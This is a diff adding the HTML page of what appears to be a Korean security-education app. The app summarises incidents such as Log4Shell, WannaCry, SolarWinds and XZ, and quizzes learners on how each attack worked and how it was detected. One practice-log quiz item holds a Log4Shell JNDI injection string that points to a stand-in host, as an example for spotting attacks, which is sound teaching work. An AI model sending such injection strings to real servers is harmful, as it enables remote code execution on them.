@@ -1,0 +1,615 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'sha256-7CxBj5+rlldLrKDwf5OU/E51gbvVfO1MnSqgma1cWnw=' 'sha256-Sh2LpFEwb+ivQeaPhHswbrwGRsVsITXkQNZs/YVXkYg='; img-src 'self'; manifest-src 'self'; worker-src 'self'; connect-src 'self'; style-src 'unsafe-inline' https://cdn.jsdelivr.net https://fonts.googleapis.com; font-src https://cdn.jsdelivr.net https://fonts.gstatic.com; base-uri 'none'; form-action 'none'">
+<meta name="description" content="하루에 하나씩 유명한 보안 사고를 읽고 퀴즈를 맞혀 펫을 키우는 앱">
+<meta name="color-scheme" content="light dark">
+<meta name="theme-color" content="#f7f6fd" media="(prefers-color-scheme:light)"><meta name="theme-color" content="#1d1830" media="(prefers-color-scheme:dark)">
+<meta name="apple-mobile-web-app-capable" content="yes"><meta name="apple-mobile-web-app-title" content="보안 데일리">
+<title>보안 데일리</title>
+<link rel="manifest" href="manifest.webmanifest"><link rel="icon" href="img/icon-192.png"><link rel="apple-touch-icon" href="img/icon-180.png">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/galmuri@2/dist/galmuri.css">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans+KR:wght@400;500;700&display=swap">
+<style>
+:root{--ink:#2c2340;--sub:#5f5678;--bg:#f7f6fd;--card:#fff;--line:#2c2340;--acc:#ffc83d;--on:#2c2340;--ok:#13744a;--okb:#d6f5e3;--no:#a8321f;--nob:#ffe2da;--soft:#e6e2f5}
+@media(prefers-color-scheme:dark){:root{--ink:#f3effd;--sub:#bdb3d6;--bg:#1d1830;--card:#2a2342;--line:#0e0a1c;--ok:#8ff0bd;--okb:#163f30;--no:#ffb5a3;--nob:#4d241e;--soft:#3b3259}}
+*{box-sizing:border-box}h1,h2,h3,p,ol,ul{margin:0;padding:0}ol,ul{list-style:none}
+html,body{height:100%}body{margin:0;background:var(--bg);color:var(--ink);font:17px/1.65 "IBM Plex Sans KR",sans-serif;word-break:keep-all;overflow-wrap:anywhere;overflow:hidden}
+button{font:inherit;color:inherit;border:0;background:none;padding:0;cursor:pointer;text-align:left}
+:focus-visible{outline:3px solid #2f6bff;outline-offset:3px}[tabindex="-1"]:focus{outline:0}
+.px{font-family:Galmuri11,monospace}
+#app{height:100dvh;display:grid;grid-template-rows:minmax(0,1fr)}
+#app.open{grid-template-rows:200px minmax(0,1fr)}
+/* 방 */
+#room{position:relative;overflow:hidden;background:#333}#room>canvas{position:absolute;inset:0;width:100%;height:100%;image-rendering:pixelated}
+#pet{position:absolute;left:50%;transform:translateX(-50%);display:block}
+.box{background:var(--card);color:var(--ink);border:4px solid var(--line);clip-path:polygon(4px 0,calc(100% - 4px) 0,calc(100% - 4px) 4px,100% 4px,100% calc(100% - 4px),calc(100% - 4px) calc(100% - 4px),calc(100% - 4px) 100%,4px 100%,4px calc(100% - 4px),0 calc(100% - 4px),0 4px,4px 4px)}
+.hud{position:absolute;top:max(14px,env(safe-area-inset-top));left:14px;right:14px;display:flex;justify-content:space-between;align-items:flex-start;gap:10px;pointer-events:none}
+.hud .box{padding:6px 12px;font-size:16px;line-height:1.5}.hud svg{display:block;margin-top:3px}
+#say{position:absolute;left:50%;transform:translateX(-50%);padding:8px 16px;max-width:min(88%,420px);width:max-content;text-align:center;font-size:17px;line-height:1.5}
+.dock{position:absolute;left:12px;right:12px;bottom:max(18px,env(safe-area-inset-bottom));display:flex;gap:8px;justify-content:center}
+.dock button{flex:1;max-width:132px;padding:12px 2px 10px;text-align:center;font-size:16px;line-height:1.35;border-bottom-width:9px}.dock button:active{border-bottom-width:4px;margin-top:5px}
+.dock canvas{display:block;margin:0 auto 6px;width:40px;height:40px;image-rendering:pixelated}.dock [data-v=news]{background:var(--acc);color:var(--on)}
+.open .dock,.open #say{display:none}
+@media(max-width:899px){.open #nm{display:none}.open .hud svg{width:71px;height:12px;margin:6px 0}.open .hud .box{padding:3px 8px}}
+/* 패널 */
+#panel{display:none;overflow:auto;padding:20px 20px 40px;border-top:4px solid var(--line)}.open #panel{display:block}
+.bar{display:flex;align-items:center;gap:12px;margin-bottom:18px}.pips{display:flex;gap:5px;flex:1}.pips i{height:12px;flex:1;background:var(--soft)}.pips .ok{background:#2fb777}.pips .no{background:#f08a6f}.pips .cur{background:var(--acc);box-shadow:0 0 0 3px var(--ink)}
+.x{min-width:44px;height:44px;text-align:center;font-size:18px}
+h2{font-size:25px;line-height:1.38;letter-spacing:-.02em;text-wrap:pretty}.src{color:var(--sub);font-size:15px;margin:8px 0 18px}.src q{display:block;quotes:none}
+.kind{display:inline-block;background:var(--ink);color:var(--bg);padding:2px 10px;font-size:15px;margin-bottom:10px}
+.sum li{padding:0 0 12px 22px;position:relative}.sum li::before{content:"";position:absolute;left:0;top:.58em;width:10px;height:10px;background:var(--acc);box-shadow:0 0 0 2px var(--line)}
+.term{font-weight:700;border-bottom:3px dotted currentColor;line-height:1.3}.term[aria-expanded=true]{background:var(--acc);color:var(--on)}
+.def{background:var(--soft);padding:12px 16px;margin:2px 0 14px}.def b{display:block}
+.go{display:block;width:100%;background:var(--acc);color:var(--on);border:4px solid var(--line);border-bottom-width:9px;padding:13px 16px;font-size:18px;text-align:center;margin-top:14px}.go:active{border-bottom-width:4px;margin-top:19px}
+.orig{display:inline-block;color:inherit;padding:8px 0;font-weight:500;text-underline-offset:4px}
+.opts{display:grid;gap:10px;margin-top:18px}.opts button{border:3px solid var(--ink);background:var(--card);padding:14px 16px;font-weight:500;line-height:1.45}.opts button:disabled{cursor:default;color:var(--sub);border-color:var(--soft)}
+.opts .ok:disabled{background:var(--okb);border-color:var(--ok);color:var(--ink)}.opts .no:disabled{background:var(--nob);border-color:var(--no);color:var(--ink)}
+.opts [aria-pressed=true]{background:var(--acc);color:var(--on)}
+.lv{display:flex;gap:12px;align-items:center;margin-bottom:10px;font-size:16px}.lv .kind{margin:0}.lv>:last-child{margin-left:auto}
+.fill{background:var(--soft);padding:16px 18px;margin-top:16px;font-size:18px;line-height:2.1}.slot{display:inline-block;vertical-align:middle;min-width:96px;min-height:36px;line-height:1.5;padding:2px 10px;text-align:center;font-weight:700;background:var(--card);border:3px solid var(--ink);margin:0 2px}span.slot{border-style:dashed}.slot.ok{background:var(--okb);border-color:var(--ok);color:var(--ink)}.slot.no{background:var(--nob);border-color:var(--no);color:var(--ink);text-decoration:line-through}
+.chips{display:flex;flex-wrap:wrap}.fix{margin-top:14px}.seq button{display:flex;gap:12px;align-items:center}.seq i{flex:none;width:32px;height:32px;border:3px solid currentColor;display:grid;place-items:center;font:normal 16px Galmuri11,monospace;line-height:1}
+.log button{font:15px/1.5 ui-monospace,Menlo,"Nanum Gothic Coding",monospace}
+.go:disabled{background:var(--soft);color:var(--sub);cursor:default;border-bottom-width:9px;margin-top:14px}.plain{background:var(--card);color:var(--ink)}.sub{display:flex;justify-content:space-between;gap:16px;margin-top:8px}.sub button{text-decoration:underline}
+.res{margin-top:16px}.res p+p{margin-top:8px}.res b{font-size:19px;display:block}.res.ok b{color:var(--ok)}.res.no b{color:var(--no)}
+.list{display:grid;gap:12px;margin-top:18px}.list button{display:grid;grid-template-columns:auto 1fr;gap:4px 16px;align-items:center;border:4px solid var(--line);background:var(--card);padding:12px 16px;width:100%}
+.list button[aria-pressed=true]{background:var(--acc);color:var(--on)}.list button:disabled{opacity:.6;cursor:default}.list canvas{width:96px;image-rendering:pixelated}.list .f{width:64px;padding:4px;background:#fff3d6}.list b{font-size:19px;display:block;line-height:1.4}.list span{font-size:16px;line-height:1.5;display:block}
+.tabs{display:flex;gap:8px}.tabs button{flex:1;text-align:center;padding:10px 4px;border:3px solid var(--ink);background:var(--card)}.tabs [aria-pressed=true]{background:var(--ink);color:var(--bg)}
+.tiles{display:grid;grid-template-columns:repeat(auto-fill,minmax(128px,1fr));gap:10px;margin-top:16px}.tiles button{border:3px solid var(--line);background:var(--card);padding:10px 8px 12px;text-align:center;line-height:1.4}.tiles [aria-pressed=true]{background:var(--acc);color:var(--on)}.tiles canvas{display:block;height:84px;max-width:100%;margin:0 auto 8px;image-rendering:pixelated;object-fit:contain}.tiles b,.tiles span{display:block;font-size:16px}.tiles span{font-size:15px}
+.buy{position:sticky;bottom:-40px;background:var(--bg);padding:2px 0 12px}
+.lic{font-size:15px;margin-top:10px;color:var(--sub)}.lic summary{cursor:pointer;padding:6px 0}.lic a{color:inherit}
+.hint{color:var(--sub);font-size:15px;margin-top:16px}
+.nb{white-space:nowrap}
+.tiles button{position:relative}.tiles em{position:absolute;top:6px;left:6px;font:normal 12px Galmuri11,monospace;background:#e23b3b;color:#fff;padding:1px 6px}
+.more{font-size:19px;margin:34px 0 8px}.heads li{padding:10px 0;border-bottom:2px solid var(--soft)}.heads a{color:inherit;font-weight:500;text-underline-offset:4px}.heads span{display:block;color:var(--sub);font-size:15px}
+#app{display:none}.js #app{display:grid}.js #plain{display:none}
+#plain{max-width:760px;margin:0 auto;padding:28px 20px 60px;overflow:auto;height:100%}#plain h1{font:28px Galmuri11,monospace;margin-bottom:6px}#plain article{border:4px solid var(--line);background:var(--card);padding:18px 20px;margin-top:18px}#plain h2{font-size:22px}#plain a{color:inherit}
+.pop{position:absolute;font-size:22px;color:#fff;text-shadow:3px 0 #2c2340,-3px 0 #2c2340,0 3px #2c2340,0 -3px #2c2340;right:18px;top:100px;animation:up 1.3s steps(12) forwards;pointer-events:none;white-space:nowrap}@keyframes up{to{translate:0 -40px;opacity:0}}
+@media(min-width:900px){#app,#app.open{grid-template:minmax(0,1fr)/minmax(0,1fr) 480px}#panel{display:block;border-top:0;border-left:4px solid var(--line);padding:30px 34px 50px}.open .dock{display:flex}.open #say{display:block}.x{display:none}h2{font-size:28px}.hud{top:22px;left:24px;right:24px}.hud .box{font-size:18px}.dock{bottom:28px}#say{font-size:20px}}
+@media(prefers-reduced-motion:reduce){.pop{animation-timing-function:step-end}}
+</style>
+</head>
+<body>
+<div id="plain"><h1>보안 데일리</h1><p>유명한 보안 사고 모음. 자바스크립트를 켜면 펫과 퀴즈가 나와요.</p><article><p>어떻게 뚫렸나</p><h2>Log4Shell: 기록 한 줄 남겼을 뿐인데 서버를 빼앗겼다</h2><p>CISA, 2021년 12월</p><ul><li>Log4j는 자바 프로그램이 로그를 남길 때 쓰는 부품이에요. 2021년 12월 10일에 취약점 CVE-2021-44228이 공개됐어요.</li><li>Log4j는 기록할 글자 안에 특별한 주문이 있으면 그대로 실행했어요. 그 주문이 JNDI로 바깥 서버의 코드를 불러왔어요.</li><li>공격자는 주문이 든 요청만 보내면 서버를 완전히 조종할 수 있었어요. 심각도는 10점 만점에 10점이에요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>Log4Shell: 패치 한 번으로 끝나지 않은 이유</h2><p>CISA, 2021년 12월</p><ul><li>CISA는 자산 목록부터 만들라고 했어요. 어떤 제품 안에 Log4j가 들었는지 모르면 고칠 수도 없어요.</li><li>자바를 업데이트하는 것으로는 부족해요. Log4j 부품 자체를 새 버전으로 바꿔야 해요.</li><li>이미 뚫렸다고 가정하고 위협 헌팅도 하라고 했어요. 공격자가 들어온 뒤 구멍을 대신 막아 숨기도 하기 때문이에요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>공개된 서비스 공격 (T1190)</h2><p>MITRE ATT&amp;CK 기법 번호예요</p><ul><li>인터넷에 열려 있는 서버의 약점을 노려 안으로 처음 들어오는 방법이에요.</li><li>약점은 프로그램 버그일 수도 있고 설정 실수일 수도 있어요.</li><li>Log4Shell로 웹 서버를 뚫는 것도 여기에 들어가요.</li></ul><a href="https://attack.mitre.org/techniques/T1190/" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>워너크라이: 클릭하지 않아도 옮는 랜섬웨어</h2><p>CISA, 2017년 5월</p><ul><li>2017년 5월 12일, 파일을 잠그고 돈을 요구하는 랜섬웨어가 몇 시간 만에 퍼졌어요. 150개가 넘는 나라에서 감염이 보고됐어요.</li><li>윈도우의 파일 공유 기능 SMB의 취약점을 이용했어요. 그래서 사람이 누르지 않아도 옆 컴퓨터로 옮겨 갈 수 있었어요.</li><li>Microsoft는 두 달 전인 3월 14일에 이미 패치를 내놨어요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2017/05/12/indicators-associated-wannacry-ransomware" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>워너크라이: 이상한 주소 하나가 멈춤 단추였다</h2><p>CISA, 2017년 5월</p><ul><li>이 악성 프로그램은 실행되면 먼저 아주 길고 이상한 도메인에 접속해 봤어요.</li><li>접속되면 그대로 멈추고, 안 되면 감염을 시작했어요. 이런 장치를 킬 스위치라고 불러요.</li><li>막는 방법은 패치하기, 권한 줄이기, 그리고 따로 떼어 둔 백업이에요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2017/05/12/indicators-associated-wannacry-ransomware" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>횡적 이동 (Lateral Movement)</h2><p>래터럴 무브먼트라고 읽어요</p><ul><li>처음 들어간 컴퓨터에서 옆 컴퓨터로 옮겨 다니는 단계예요.</li><li>처음 뚫린 곳이 진짜 목표인 경우는 드물어서, 공격자는 안에서 더 움직여야 해요.</li><li>훔친 계정으로 정상 프로그램을 쓰며 움직이면 찾기가 더 어려워요.</li></ul><a href="https://attack.mitre.org/tactics/TA0008/" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>SolarWinds: 정식 업데이트에 뒷문이 들어 있었다</h2><p>CISA, 2020년 12월</p><ul><li>SolarWinds Orion은 회사의 서버와 네트워크를 한눈에 지켜보는 관리 프로그램이에요.</li><li>공격자는 제품을 만드는 과정에 끼어들어 악성 파일을 넣었어요. 그 파일에는 회사의 진짜 코드 서명까지 붙었어요.</li><li>이런 방식을 공급망 공격이라고 해요. 미국 정부 기관도 피해를 봤어요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa20-352a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>SolarWinds: 조용히 바깥에 전화 건 서버</h2><p>CISA, 2020년 12월</p><ul><li>설치된 뒷문은 avsvmcloud.com이라는 바깥 주소를 피해 기관마다 다르게 만들어 찾았어요.</li><li>공격자는 DNS 응답으로 신호를 주고받으며 다음 명령을 내렸어요. 이런 연결을 C2라고 해요.</li><li>Orion은 권한이 아주 큰 계정을 써요. 그래서 이 서버 하나가 뚫리면 다른 곳까지 위험해져요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa20-352a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>공급망 공격 (T1195)</h2><p>MITRE ATT&amp;CK 기법 번호예요</p><ul><li>제품이 사용자에게 도착하기 전에 미리 손대는 공격이에요.</li><li>소스 코드를 바꾸거나, 업데이트를 나눠 주는 길을 바꾸거나, 완성된 파일을 바꿔치기해요.</li><li>한 곳만 뚫어도 그 제품을 쓰는 많은 곳에 닿을 수 있어요.</li></ul><a href="https://attack.mitre.org/techniques/T1195/002/" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>MOVEit: 파일 보내는 서버 하나로 자료가 줄줄이 새다</h2><p>CISA, 2023년 6월</p><ul><li>MOVEit Transfer는 회사끼리 큰 파일을 안전하게 주고받을 때 쓰는 프로그램이에요.</li><li>2023년 5월 27일부터 CL0P이라는 조직이 아무도 몰랐던 SQL 인젝션 취약점을 공격했어요. 번호는 CVE-2023-34362예요.</li><li>고칠 방법이 나오기 전에 공격받았으니 제로데이예요. 서버에 저장된 자료가 도난당했어요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-158a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>MOVEit: 진짜와 한 글자 다른 파일</h2><p>CISA, 2023년 6월</p><ul><li>공격자는 서버에 웹셸을 심었어요. 이름은 human2.aspx로, 원래 있던 human.aspx와 비슷하게 지었어요.</li><li>이 파일은 정해진 암호가 든 요청에만 대답했어요. 그 뒤 자료 내려받기나 사용자 만들기를 시킬 수 있었어요.</li><li>CL0P은 요즘 파일을 잠그기보다 훔친 자료를 공개하겠다고 협박하는 쪽을 많이 써요.</li></ul><a href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-158a" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>웹셸 (T1505.003)</h2><p>MITRE ATT&amp;CK 기법 번호예요</p><ul><li>공개된 웹 서버에 올려 둔 작은 스크립트예요. 공격자에게 서버로 가는 뒷문이 돼요.</li><li>취약점을 패치해도 이미 올라간 웹셸은 그대로 남아요.</li><li>웹 폴더의 새 파일과, 웹 서버 프로그램이 명령창을 여는 모습을 살피면 찾는 데 도움이 돼요.</li></ul><a href="https://attack.mitre.org/techniques/T1505/003/" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>Heartbleed: 살아 있냐고 물었더니 비밀까지 대답했다</h2><p>CISA, 2014년 4월</p><ul><li>OpenSSL은 인터넷 통신을 암호로 감싸 주는 부품이에요. 2014년 4월에 여기서 취약점 CVE-2014-0160이 공개됐어요.</li><li>연결이 살아 있는지 묻는 “하트비트” 기능이 문제였어요. 받은 글자보다 더 길게 돌려 달라고 해도 확인하지 않았어요.</li><li>그래서 옆에 있던 메모리 내용이 한 번에 최대 64KB씩 딸려 나갔어요. 공격자는 원하는 만큼 되풀이할 수 있었어요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2014/04/08/openssl-heartbleed-vulnerability-cve-2014-0160" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>Heartbleed: 고친 다음에 열쇠도 바꿔야 하는 이유</h2><p>CISA, 2014년 4월</p><ul><li>고친 버전은 OpenSSL 1.0.1g예요. 하지만 업데이트만으로는 끝나지 않아요.</li><li>취약한 동안 쓰던 개인 열쇠는 이미 새어 나갔다고 보고 새로 만들어야 해요.</li><li>CISA 자료는 순방향 비밀성도 권했어요. 나중에 열쇠가 새어도 예전 대화는 지킬 수 있어요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2014/04/08/openssl-heartbleed-vulnerability-cve-2014-0160" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>버퍼 초과 읽기 (CWE-126)</h2><p>MITRE가 정리한 약점 번호예요</p><ul><li>정해진 칸(버퍼)을 넘어서 그 뒤의 메모리까지 읽는 실수예요.</li><li>Heartbleed도 버퍼를 넘어서 읽은 사고예요. 넘어서 “쓰는” 실수는 버퍼 오버플로라고 해요.</li><li>CWE는 실수의 종류, CVE는 특정 제품에서 발견된 취약점 하나하나예요.</li></ul><a href="https://cwe.mitre.org/data/definitions/126.html" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>3CX: 회사 전화 앱에 악성 코드가 딸려 왔다</h2><p>CISA, 2023년 3월</p><ul><li>3CX 데스크톱 앱은 컴퓨터로 전화와 화상 회의를 하는 프로그램이에요.</li><li>2023년 3월, 정식 앱에 악성 코드가 들어 있다는 사실이 알려졌어요. 이렇게 정상 프로그램인 척하는 것을 트로이 목마라고 해요.</li><li>윈도우와 맥의 특정 버전이 해당됐고, 번호는 CVE-2023-29059예요. SolarWinds처럼 공급망 공격이에요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2023/03/30/supply-chain-attack-against-3cxdesktopapp" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>3CX: 어느 버전을 누가 쓰는지 알아야 막는다</h2><p>NVD, 2023년 3월</p><ul><li>윈도우용은 18.12.407과 18.12.416, 맥용은 18.11.1213부터 18.12.416 사이의 네 버전에 악성 코드가 있었어요.</li><li>CISA는 공개된 침해 지표로 우리 회사에도 흔적이 있는지 찾아보라고 했어요.</li><li>앱을 지우는 것만으로는 부족해요. 그 앱이 자식 프로세스를 띄우거나 낯선 곳에 접속했는지도 봐야 해요.</li></ul><a href="https://nvd.nist.gov/vuln/detail/CVE-2023-29059" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>침해 지표 (IOC)</h2><p>아이오시라고 읽어요</p><ul><li>공격이 곧 있거나, 진행 중이거나, 이미 뚫렸을 수 있음을 알려 주는 기술적인 단서예요.</li><li>악성 파일의 해시, 공격자의 IP 주소와 도메인이 대표적이에요.</li><li>공격자가 주소나 파일을 바꾸면 금방 낡아요. 그래서 행동을 보는 탐지와 함께 써요.</li></ul><a href="https://csrc.nist.gov/glossary/term/indicator_of_compromise" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>어떻게 뚫렸나</p><h2>XZ: 접속이 조금 느린 게 이상했다</h2><p>oss-security, 2024년 3월</p><ul><li>XZ Utils는 파일을 압축하는 무료 프로그램이에요. 여러 리눅스에 들어 있어요.</li><li>개발자 안드레스 프로인트는 SSH 로그인이 CPU를 너무 많이 쓰는 걸 이상하게 여겼어요. 파고들어 보니 뒷문이 있었어요.</li><li>악성 코드는 5.6.0과 5.6.1 버전에 있었고, CVE-2024-3094로 등록됐어요. 심각도는 10점이에요.</li></ul><a href="https://www.openwall.com/lists/oss-security/2024/03/29/4" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>흔적과 막는 법</p><h2>XZ: 소스 코드에는 없고 배포 파일에만 있었다</h2><p>CISA, 2024년 3월</p><ul><li>뒷문을 켜는 코드 일부는 공개된 저장소에는 없고, 내려받는 압축 파일에만 있었어요. 나머지는 시험용 파일로 위장했어요.</li><li>CISA는 안전한 이전 버전(예: 5.4.6)으로 내리고 수상한 흔적을 찾아보라고 했어요.</li><li>늘 최신 버전이 정답은 아니에요. 이번에는 새 버전이 문제였어요.</li></ul><a href="https://www.cisa.gov/news-events/alerts/2024/03/29/reported-supply-chain-compromise-affecting-xz-utils-data-compression-library-cve-2024-3094" target="_blank" rel="noopener noreferrer">원문 보기</a></article><article><p>오늘의 보안 용어</p><h2>SBOM (소프트웨어 재료표)</h2><p>에스봄이라고 읽어요</p><ul><li>프로그램 안에 어떤 부품이 들어 있는지 적은 목록이에요. 과자 봉지의 원재료명과 같아요.</li><li>XZ나 Log4j 같은 사고가 나면 “우리 제품에도 있나?”를 빨리 찾을 수 있어요.</li><li>목록이 있다고 안전해지는 것은 아니에요. 새 취약점 소식과 맞춰 봐야 쓸모가 있어요.</li></ul><a href="https://www.cisa.gov/sbom" target="_blank" rel="noopener noreferrer">원문 보기</a></article><h2>요즘 보안 소식</h2><ul><li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-138442" target="_blank" rel="noopener noreferrer">ServiceNow ServiceNow AI Platform 취약점 악용 확인 (CVE-2026-138442)</a> CISA KEV, 12월 22일</li><li><a href="https://www.boho.or.kr/kr/bbs/view.do?searchCnd=&amp;bbsId=B0000133&amp;searchWrd=&amp;menuNo=205020&amp;pageIndex=1&amp;categoryCode=&amp;nttId=73343" target="_blank" rel="noopener noreferrer">VMware 제품 보안 업데이트 권고</a> 보호나라, 12월 22일</li><li><a href="https://www.dailysecu.com/news/articleView.html?idxno=210443" target="_blank" rel="noopener noreferrer">AI 기업 업스테이지, 개발자 콘솔 이용자 개인정보·결제정보 유출</a> 데일리시큐, 12월 22일</li><li><a href="https://www.dailysecu.com/news/articleView.html?idxno=210454" target="_blank" rel="noopener noreferrer">스마트카라, A/S 관리시스템 해킹으로 고객정보 유출…기존 시스템 폐쇄 결정</a> 데일리시큐, 12월 23일</li><li><a href="https://www.darkreading.com/mobile-security/zero-click-rce-chain-devices-takeover-google-messages" target="_blank" rel="noopener noreferrer">Zero-Click RCE Chain Opens Devices to Takeover via Google Messages</a> Dark Reading, 12월 23일</li></ul><p>2026-12-23 15:41 기준</p></div>
+<div id="app"><main id="room"><canvas id="bg" aria-hidden="true"></canvas><button id="pet" aria-label="쓰다듬기"></button>
+<div class="hud px"><div class="box"><span id="nm"></span><svg id="hp" viewBox="0 0 118 20" width="118" height="20" role="img"></svg></div><div class="box"><span id="coin"></span></div></div>
+<p id="say" class="box px" aria-live="polite"></p>
+<nav class="dock px" id="dock"><button class="box" data-v="news"><canvas></canvas><span id="left"></span></button><button class="box" data-v="food"><canvas></canvas>밥 주기</button><button class="box" data-v="shop"><canvas></canvas>꾸미기</button><button class="box" data-v="pets"><canvas></canvas>친구</button></nav></main>
+<section id="panel" aria-label="사건과 메뉴"></section></div>
+<script type="application/json" id="today">{"cases":[{"id":"log4shell","name":"Log4Shell","news":[{"kind":"어떻게 뚫렸나","title":"Log4Shell: 기록 한 줄 남겼을 뿐인데 서버를 빼앗겼다","source":"CISA, 2021년 12월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a","license":{"text":"미국 정부 공개 자료"},"points":["[Log4j]는 자바 프로그램이 [로그]를 남길 때 쓰는 부품이에요. 2021년 12월 10일에 취약점 CVE-2021-44228이 공개됐어요.","Log4j는 기록할 글자 안에 특별한 주문이 있으면 그대로 실행했어요. 그 주문이 [JNDI]로 바깥 서버의 코드를 불러왔어요.","공격자는 주문이 든 요청만 보내면 서버를 완전히 조종할 수 있었어요. 심각도는 10점 만점에 10점이에요."],"terms":{"Log4j":"자바 프로그램에서 기록을 남겨 주는 무료 부품이에요. 아주 많은 제품 속에 들어 있어요.","로그":"누가 언제 무엇을 했는지 프로그램이 남기는 기록이에요.","JNDI":"자바 프로그램이 이름만으로 바깥의 자료를 찾아오게 해 주는 기능이에요."},"quiz":[{"type":"pick","level":1,"question":"Log4Shell의 원인에 가장 가까운 것은?","options":["기록할 글자 속 주문을 실행했다","관리자 비밀번호가 너무 쉬웠다","로그 파일이 너무 커졌다"],"answer":[0],"hint":"글자를 “적기만” 해야 하는데 다른 일까지 했어요.","explain":"밖에서 온 글자는 그냥 글자로만 다뤄야 해요. 입력을 명령처럼 해석하는 순간 문제가 생겨요. SQL 인젝션도 뿌리가 같아요.","why_wrong":["","비밀번호 없이도 공격할 수 있었어요.","용량 문제가 아니에요."]},{"type":"order","level":2,"question":"공격이 일어나는 순서대로 눌러 보세요.","options":["서버가 공격자의 코드를 받아 실행한다","공격자가 주문이 든 요청을 보낸다","Log4j가 주문을 풀어 바깥 서버에 접속한다","서버가 요청 내용을 로그로 남기려 한다"],"answer":[1,3,2,0],"hint":"로그를 남기려는 순간에 주문이 풀려요.","explain":"요청 → 기록 → 바깥 접속 → 실행이에요. 셋째 단계에서 서버가 “밖으로” 나가는 접속을 막아 두면 여기서 끊을 수도 있어요."}]},{"kind":"흔적과 막는 법","title":"Log4Shell: 패치 한 번으로 끝나지 않은 이유","source":"CISA, 2021년 12월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a","license":{"text":"미국 정부 공개 자료"},"points":["CISA는 [자산 목록]부터 만들라고 했어요. 어떤 제품 안에 Log4j가 들었는지 모르면 고칠 수도 없어요.","자바를 업데이트하는 것으로는 부족해요. Log4j 부품 자체를 새 버전으로 바꿔야 해요.","이미 뚫렸다고 가정하고 [위협 헌팅]도 하라고 했어요. 공격자가 들어온 뒤 구멍을 대신 막아 숨기도 하기 때문이에요."],"terms":{"자산 목록":"회사가 가진 서버, 프로그램, 계정을 적어 둔 명단이에요.","위협 헌팅":"경보가 울리기를 기다리지 않고, 이미 들어온 공격자의 흔적을 직접 찾는 일이에요."},"quiz":[{"type":"blank","level":1,"question":"CISA가 권한 대응을 채워 보세요.","text":"{0}으로 Log4j가 있는 곳을 찾고, 고친 뒤에는 {1}으로 침입 흔적을 찾아요.","options":["위협 헌팅","광고 차단","자산 목록","자바 삭제"],"answer":[2,0],"hint":"먼저 “어디 있는지”, 그다음 “들어왔는지”예요.","explain":"자산 목록으로 위치를 알고, 고친 뒤에는 위협 헌팅으로 흔적을 찾아요. 패치는 문을 닫을 뿐, 이미 들어온 사람을 내보내지는 않아요."},{"type":"log","level":3,"question":"Log4Shell 공격 시도로 가장 의심되는 줄은? (연습용으로 만든 기록)","options":["GET /login  이름표: Mozilla/5.0","GET /search?q=log4j+update  이름표: Mozilla/5.0","GET /  이름표: ${jndi:ldap://bad.example/a}","GET /old-page  이름표: Mozilla/5.0  404"],"answer":[2],"hint":"${ }로 감싼 부분이 주문이에요.","explain":"${jndi:ldap://…}가 “저 주소에서 가져와”라는 주문이에요. 이름표(User-Agent)처럼 서버가 자주 기록하는 칸에 넣어 노려요. 실제 공격은 글자를 쪼개 숨기기도 해서 이 모양만 찾으면 놓칠 수 있어요.","why_wrong":["평범한 로그인 화면 요청이에요.","log4j를 검색했을 뿐, 주문은 없어요.","","없는 페이지를 찾은 요청이에요. 흔한 일이에요."]}]}],"term":{"kind":"오늘의 보안 용어","title":"공개된 서비스 공격 (T1190)","source":"MITRE ATT\u0026CK 기법 번호예요","url":"https://attack.mitre.org/techniques/T1190/","source_name":"MITRE ATT\u0026CK","points":["인터넷에 열려 있는 서버의 약점을 노려 안으로 처음 들어오는 방법이에요.","약점은 프로그램 버그일 수도 있고 [설정 실수]일 수도 있어요.","Log4Shell로 웹 서버를 뚫는 